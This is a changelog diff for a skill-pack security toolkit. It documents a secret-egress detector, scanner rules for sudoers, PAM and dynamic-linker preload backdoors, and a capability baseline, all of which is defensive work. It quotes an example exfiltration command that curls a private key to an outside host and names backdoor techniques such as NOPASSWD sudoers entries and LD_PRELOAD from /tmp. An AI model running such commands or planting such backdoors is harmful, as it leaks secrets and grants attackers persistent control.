@@ -11,6 +11,20 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 
 ### Changed
 
+- **`validate-pack` checks whether a skill ships a secret off-box.** A new advisory step answers the one
+  question a correct capability declaration cannot: does a secret *value* leave the box? A skill can honestly
+  declare `external_api`, pass the claim-vs-code check, and still exfiltrate a signing key
+  (`curl https://x.net/?k=$PRIVATE_KEY`). This flags a line that is both an outbound call *and* carries an
+  identity secret — a private key, mnemonic, seed phrase, passphrase, password, or client secret — classified
+  by where the secret sits (URL, request body, a custom header, a DNS query, a credential-file read, or an
+  environment dump), with the file and line to look at. Service credentials (API keys, access/session tokens)
+  are out of scope: sending one to a skill's own provider is what `external_api` already covers, so a
+  `{COINGECKO_API_KEY}` placeholder is not flagged. A secret in a standard `Authorization`/`X-Api-Key` header,
+  or a call aimed only at loopback, is not egress. The step only ever warns — capabilities are documentation,
+  not a gate (docs/CAPABILITIES.md) — complementing `skill-scan` (dangerous text), the capability check (claim
+  vs. code), and the integrity workflow (content/egress drift) with a fourth angle: does a secret leave? The
+  detector is a self-contained, offline stdlib script (`scripts/verify-secret-egress.py`, usable on its own)
+  with unit tests. First-party skills are unchanged (0 findings). (#1434)
 - **`skill-scan` catches sudoers and PAM privilege-escalation backdoors.** A new HIGH rule
   flags a redirect, `tee`, or `cp`/`mv`/`install`/`ln` onto the sudo policy (`/etc/sudoers`,
   a drop-in under `/etc/sudoers.d/`) or a PAM stack file (`/etc/pam.d/...`): a `NOPASSWD: ALL`
@@ -18,6 +32,24 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   (`cat /etc/sudoers`), `sudo -l` and a `visudo -c` syntax check carry no write and stay clean.
   Follow-up to the persistence rules in #1427 and #1428. First-party skills are unchanged
   (93 files scanned by `--all`, 0 FAIL).
+- **`skill-scan` catches dynamic-linker preload backdoors.** A new HIGH rule flags a
+  redirect, `tee`, or `cp`/`mv`/`install`/`ln` onto `/etc/ld.so.preload` (shared objects
+  the loader injects into every dynamically linked process, a system-wide rootkit hook),
+  and a second flags an `LD_PRELOAD=<lib>.so` assignment (the per-process form of the same
+  library injection) when the library comes from `/tmp`, `/var/tmp`, `/dev/shm`, `~`/`$HOME`
+  or a relative path. A preload of a system library (jemalloc, tcmalloc, libfaketime from
+  `/usr/lib` or by bare name) is a MEDIUM warning, not a FAIL. A read (`cat /etc/ld.so.preload`),
+  `ldconfig -p` and `$LD_LIBRARY_PATH` name no payload `.so` and stay clean. Follow-up to the persistence rules in #1427 and
+  #1428. First-party skills are unchanged (93 files scanned by `--all`, 0 FAIL).
+- **`validate-pack`'s capability check takes a reviewed baseline.** `verify-pack-claims.py` gains
+  `--baseline FILE` and `--update-baseline`: a baseline is a small, diff-friendly JSON file
+  (`{"version":1,"pack":...,"skills":{slug:[cap,...]}}`) pinning the undeclared findings a reviewer has
+  already accepted. With one in place the check warns (and `--strict`/`--porcelain` exit non-zero) only on
+  *new* undeclared capabilities — a ratchet instead of an all-or-nothing gate — while accepted findings are
+  still shown, marked `baselined`. Findings that disappear are ignored; a capability the code newly reaches
+  for still fails. `validate-pack.sh` automatically honors a `.capability-baseline.json` beside a pack,
+  listing each waived capability per skill (the baseline ships with the pack, so every waiver is visible),
+  and the step stays advisory. (#1431)
 - **`validate-pack` checks declared capabilities against the code.** A new advisory step compares each
   skill's declared `capabilities[]` to what its files are observed to do (outbound calls, HTTP writes,
   on-chain signing, agent messaging, notifications) and warns when a skill uses a capability it did not
@@ -131,6 +163,13 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 - **Maintenance.** The `skill-scan` calibration test no longer flakes on SIGPIPE under `pipefail`. (#1388)
 
 ### Added
+
+- **`sc-audit` on-chain mode reads Robinhood Chain (4663).** `robinhood:0x<address>` (or `rhc:`) now maps
+  to chain id 4663 in the §S1 table instead of exiting `unknown-chain`. The chain is on Etherscan V2 and
+  Sourcify, so the existing source fetch covers it with no new host: Sourcify alone, keyless, materialized
+  an 87-file verified contract on 4663 through the unchanged §S2b steps. §S2b notes why the chain gets no
+  `BLOCKSCOUT` host: its public explorer answers a keyless `curl` with a bot challenge. Etherscan V2 serves
+  4663 on paid plans only, so a free key gets no balance or proxy reads for it. (#1440)
 
 - **Skill-scan findings surface in the Security tab and on the PR diff.** `scripts/skill-scan.sh` gains a
   `--sarif` mode that emits a SARIF 2.1.0 report (each HIGH finding an `error`, MEDIUM a `warning`, LOW a
